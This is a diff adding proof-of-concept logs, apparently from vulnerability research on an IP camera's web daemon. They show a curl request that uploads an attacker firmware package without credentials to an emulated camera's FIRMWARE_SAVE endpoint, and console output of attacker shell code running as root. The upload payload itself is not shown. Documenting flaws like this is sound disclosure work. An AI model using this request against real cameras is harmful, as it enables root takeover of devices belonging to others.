@@ -1,0 +1,38 @@
+# poc/emu/logs/http_probes.txt  (host -> emulated camera, no credentials of any kind; only the host path of the
+# body file after --data-binary is shortened here):
+$ curl -q --noproxy '*' --connect-timeout 2 --http1.1 -i -sS -H Expect: -H 'Connection: close' --max-time 480 'http://127.0.0.1:42321/cgi-bin/cmd/update?FIRMWARE_SAVE' -X POST -H 'Content-Type: multipart/form-data; boundary=----PoCBoundaryB1509' --data-binary @upload_body.bin
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+Content-Type: text/plain; charset=utf-8
+Content-Length: 3
+Connection: close
+Cache-Control: no-cache,no-store
+
+OK
+# poc/emu/logs/console.log  (guest serial console; what the vendor web daemon did with the unauthenticated upload)
+HttpFormParser: file:A1D-504-S1.06.18-AC-pwned.upg(57265259)
+120331 00:00:33.451 L4 FW HandleFwSaveCmd   70        
+120331 00:00:33.452 L3 FW RebootStage  682            tuggle rebooting by CgiHandleFwSaveCmd, uptime=47, maxSec2Wait=900
+[... 42 vendor log line(s) omitted ...]
+Erase mtd_bootp2
+[STUB flash_eraseall] /dev/mtd3
+[STUB flash_eraseall] /dev/mtd5
+Write firmware image ...
+[STUB nandwrite] dev=/dev/mtd3 source=stdin bytes=3232776 sha256=07268d287c2bb3a1df3b4ede4ca7b578b1ef00c4db7c31f984d4ceaf8c68ac96
+[STUB nandwrite] dev=/dev/mtd5 source=stdin bytes=69074944 sha256=bbf7c3d1b005837f002109199d5ecedac7ee4265c2e6be8633212241677bfd09
+[... 1 vendor log line(s) omitted ...]
+./fw_upg_patch/fw_upg_patch.sh: update bootloader variables
+[... 6 vendor log line(s) omitted ...]
+[PAYLOAD-B15-09] fw_upg_patch.sh from the attacker package is executing: uid=0 euid=0
+[PAYLOAD-B15-09] started by parent pid 696: /bin/sh /etc/init.d/firmware save 1 /var/www/images/tmp/u300313 0 
+[... 6 vendor log line(s) omitted ...]
+20120331-00:01:33 	/etc/init.d/watchdog start
+[... 1 vendor log line(s) omitted ...]
+### PoC state 3
+[state] uid=uid=0(root) gid=0(root)
+[state] firmware: FIRMWARE_VERSION='A1D-504-S1.06.18-AC'
+120331 00:01:33.948 L3 FW MsgCmdHandle  859           received SAVE_REBOOT command
+[... 1 vendor log line(s) omitted ...]
+[state] MARKER /var/run/PWNED_INDEX_SOURCE = 'owned'  <- written by attacker-supplied shell code
+[state] MARKER /var/run/PWNED_AUTO_UPGRADE = 'owned'  <- written by attacker-supplied shell code
+[state] MARKER /var/run/PWNED_HTTP_UPLOAD = 'owned'  <- written by attacker-supplied shell code
